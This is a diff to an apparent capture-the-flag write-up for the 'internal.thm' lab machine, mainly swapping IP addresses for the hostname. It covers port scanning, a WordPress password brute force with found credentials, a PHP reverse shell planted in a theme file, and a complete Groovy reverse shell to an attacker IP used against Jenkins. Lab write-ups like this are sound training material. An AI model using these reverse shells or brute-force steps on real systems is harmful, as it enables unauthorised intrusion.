@@ -56,10 +56,10 @@ nmap -sS -sV -sC -vv -T5 10.48.151.143 -oN scan.txt -A
 Navigating to `http://internal.thm` displayed the default Apache2 Ubuntu page. Directory fuzzing with `gobuster` revealed hidden paths:
 
 ```bash
-http://10.49.171.185/
+http://internal.thm/
 ```
 ```bash
-gobuster dir -u http://10.49.171.185 -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -x php,html,txt
+gobuster dir -u http://internal.thm -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -x php,html,txt
 ```
 
 * **`/blog`** — WordPress CMS installation
@@ -88,11 +88,11 @@ wpscan --url http://internal.thm/blog -U admin -P /usr/share/wordlists/rockyou.t
 * **Discovered Credentials:** `admin : my2boys`
 
 ```bash
-http://10.49.171.185/blog/wp-login.php
+http://internal.thm/blog/wp-login.php
 ```
 or
 ```bash
-http://10.49.171.185/blog/wp-admin
+http://1internal.thm/blog/wp-admin
 ```
 
 
@@ -101,7 +101,7 @@ http://10.49.171.185/blog/wp-admin
 After Admin page Login
 1. Authenticated to `http://internal.thm`.
 2. Navigated to **Appearance > Theme Editor** and selected the active theme's `404.php` template.
-3. Replaced the template contents with a PHP reverse shell pointing to the attacker IP on port `4444`.
+3. Replaced the template contents with a PHP reverse shell pointing to the attacker IP on port `1234`.
 4. Started a Netcat listener (`nc -lvnp 1234`) and triggered the payload by visiting `http://internal.thm`.
 
 Start Netcat
@@ -147,7 +147,7 @@ cat user.txt
 ```
 Use SSH
 ```bash
-ssh aubreanna@10.49.171.185
+ssh aubreanna@internal.thm
 Password:
 cd /home
 ls -la
@@ -192,7 +192,7 @@ Navigating to `http://127.0.0.1:8080` in a local browser revealed a **Jenkins** 
 3. Executed a Groovy reverse shell payload to gain access to the Jenkins Docker container:
 
 ```groovy
-String host="<ATTACKER_IP>";
+String host="192.168.128.231";
 int port=5555;
 String cmd="/bin/bash";
 Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
